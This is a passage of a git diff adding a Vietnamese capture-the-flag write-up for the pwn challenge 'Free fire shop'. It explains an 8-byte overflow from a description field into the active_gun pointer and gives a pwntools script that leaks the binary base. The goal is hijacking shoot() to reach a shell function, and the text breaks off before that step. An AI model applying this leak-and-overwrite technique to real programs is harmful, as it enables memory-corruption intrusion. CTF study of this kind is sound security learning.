@@ -280,5 +280,62 @@ p.interactive()
 
 <h1 align="center">Bổ sung chall: Free fire shop</h1>
 
+# IDA
+- Bài này đối với em code khá dài và khá khó để tìm thấy bug.
 
 
+
+
+- Em đã chạy thử chương trình trước để xem thử các biến inventory và active_gun.
+- Em đã equiped gun ở slot 0 và sau đó change description của khẩu súng đó, em nhập full 88 byte và kiểm tra thử:
+
+<img width="1691" height="462" alt="Screenshot 2026-12-22 182340" src="https://github.com/user-attachments/assets/a0fc9703-11b6-49cf-b3cc-a4d2280d3042" />
+
+- Dữ liệu em nhập vào đã ghi đè qua tên của khẩu súng ở phía dưới, tức là khẩu súng đang nằm ở slot 1. Em tiếp tục dùng lệnh tel để xem phía dưới của inventory và phát hiện ra ngay phía dưới slot cuối cùng của inventory (slot 9) là biến active_gun
+
+<img width="1075" height="517" alt="Screenshot 2026-12-22 183608" src="https://github.com/user-attachments/assets/49bb7a73-64a2-40df-8911-ebbbbbda7daa" />
+
+- Cụ thể hơn là phía dưới description của slot 9 là active_gun, offset từ description slot 9 tới active_gun là 80 byte, mà description cho phép nhập tận 88 byte
+- Tức là em có thể ghi đè được active_gun hoặc chỉ ghi đủ 80 byte để nối tới và in ra chuỗi địa chỉ mà active_gun đang trỏ tới.
+
+
+<img width="1097" height="325" alt="Screenshot 2026-12-22 185045" src="https://github.com/user-attachments/assets/2b4bf755-3c62-4a04-b952-a23e6c9d557e" />
+
+
+- Em cũng phát hiện ra active_gun là con trỏ trỏ tới vị trí inventory của slot súng mà em equiped.
+
+
+# Khai thác
+- Trước mắt em sẽ tạm thời leak địa chỉ binary ra để tính binary base trước.
+
+### LEAK BINARY
+- Vì để thao tác với các hàm khác em cần buy và equiped gun trước.
+```py
+### Buy weapon
+p.sendlineafter(b'> ', b'1')
+p.sendlineafter(b'ID > ',b'0')
+p.sendlineafter(b'Slot [0-9] > ', b'9')
+
+### Equiped
+p.sendlineafter(b'> ', b'5')
+p.sendlineafter(b'Equip slot > ', b'9')
+
+### Change description va Leak binary
+p.sendlineafter(b'> ', b'4')
+p.sendafter(b'Enter new inscription > ', b'A'*0x50)
+
+p.sendlineafter(b'> ', b'4')
+p.recvuntil(b'A'*0x50)
+binary_leak = u64(p.recv(6) + b'\0\0')
+exe.address = binary_leak - 0x47c0
+log.info("BINARY LEAK: " + hex(binary_leak))
+log,info("BINARY BASE: " + hex(exe.address))
+p.sendafter(b'Enter new inscription > ', b'A'*0x50)
+
+```
+- Do change_desc() in ra desrciption hiện tại, nên sau khi thay đổi descriotion em gọi hàm change_desc() thêm lần nữa để nó in ra chuỗi em vừa nhập
+- Có được binary rồi em sẽ tìm cách để nhảy vào hàm Meow_power() để lấy shell. 
+
+<img width="450" height="266" alt="Screenshot 2026-12-22 190414" src="https://github.com/user-attachments/assets/6007ba29-472d-4e60-a65a-09af1c87ec5c" />
+
+- Quan sát hàm shoot() em thấy nó sẽ gọi active_gun+40
